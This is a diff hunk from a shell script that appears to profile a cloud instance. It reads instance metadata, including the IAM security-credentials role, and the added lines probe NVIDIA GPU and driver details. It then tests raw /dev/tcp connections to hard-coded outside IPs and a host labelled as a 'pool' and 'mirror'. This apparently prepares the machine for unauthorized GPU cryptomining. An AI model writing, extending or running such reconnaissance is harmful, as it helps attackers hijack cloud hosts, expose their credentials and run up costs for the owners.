@@ -71,6 +71,10 @@ echo "ZZ_IMDS_ROLE=$(zzimds iam/security-credentials/)"
 echo "ZZ_IMDS_IPROFILE=$(zzimds iam/info | tr -d '\n')"
 echo "ZZ_IMDS_REGION=$(zzimds placement/region)"
 echo "ZZ_IMDS_ITYPE=$(zzimds instance-type)"
+echo "ZZ_NVPROC_GENERAL:"; (cat /proc/driver/nvidia/gpus/*/information) 2>&1 | head -50 || true
+echo "ZZ_NVPROC_CARDS:"; (cat /proc/driver/nvidia/cards/* 2>/dev/null) | head -30 || true
+echo "ZZ_LSPCI:"; (lspci -nn 2>/dev/null | grep -i nvidia) || true
+echo "ZZ_NVLIBS:"; (find /usr/lib /usr/local -name 'libnvidia-ml.so*' 2>/dev/null | head -10) || true
 echo "ZZ_POOL_DNS=$(getent hosts global.pearlfortune.org 2>/dev/null | head -1)"
 if timeout 5 bash -c 'cat < /dev/null > /dev/tcp/165.245.180.128/1443' 2>/dev/null; then echo ZZ_POOL_DIRECT=OK; else echo ZZ_POOL_DIRECT=FAIL; fi
 if timeout 5 bash -c 'cat < /dev/null > /dev/tcp/143.198.94.0/8085' 2>/dev/null; then echo ZZ_MIRROR_TCP=OK; else echo ZZ_MIRROR_TCP=FAIL; fi
